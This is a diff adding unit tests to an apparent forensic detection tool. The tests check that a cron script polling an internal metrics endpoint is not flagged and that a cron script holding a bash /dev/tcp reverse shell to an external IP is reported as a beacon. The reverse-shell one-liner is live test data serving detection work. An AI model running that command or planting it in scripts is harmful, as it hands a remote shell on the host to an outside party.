@@ -88,6 +88,23 @@ class StagedCredFile(unittest.TestCase):
         self.assertNotIn("credential file", titles(g).lower())
 
 
+class BenignScript(unittest.TestCase):
+    def test_a_cron_script_curling_an_internal_endpoint_is_not_flagged(self):
+        g = fuse({"Linux.Sys.Crontab/CronScripts": [
+            {"OSPath": "/opt/mon/report.sh", "Content": "#!/bin/sh\ncurl -s --max-time 5 http://10.0.0.20:9090/metrics > /dev/null",
+             "Hostname": "lnx-01", "ClientId": "C.aaa"}]})
+        t = titles(g).lower()
+        self.assertNotIn("beaconing", t)
+        self.assertNotIn("suspicious cron", t)
+
+    def test_a_reverse_shell_in_a_script_body_still_fires(self):
+        g = fuse({"Linux.Sys.Crontab/CronScripts": [
+            {"OSPath": "/opt/x/run.sh", "Content": "#!/bin/sh\nbash -i >& /dev/tcp/198.51.100.9/4444 0>&1",
+             "Hostname": "lnx-01", "ClientId": "C.aaa"}]})
+        # /dev/tcp/<external-ip> is a reverse shell to an external host, so it surfaces as a beacon.
+        self.assertIn("external address", titles(g).lower())
+
+
 class RootKey(unittest.TestCase):
     def test_a_root_key_with_a_non_standard_comment_is_a_lead(self):
         g = fuse({"Linux.Ssh.AuthorizedKeys": [{"OSPath": "/root/.ssh/authorized_keys", "comment": "mail",
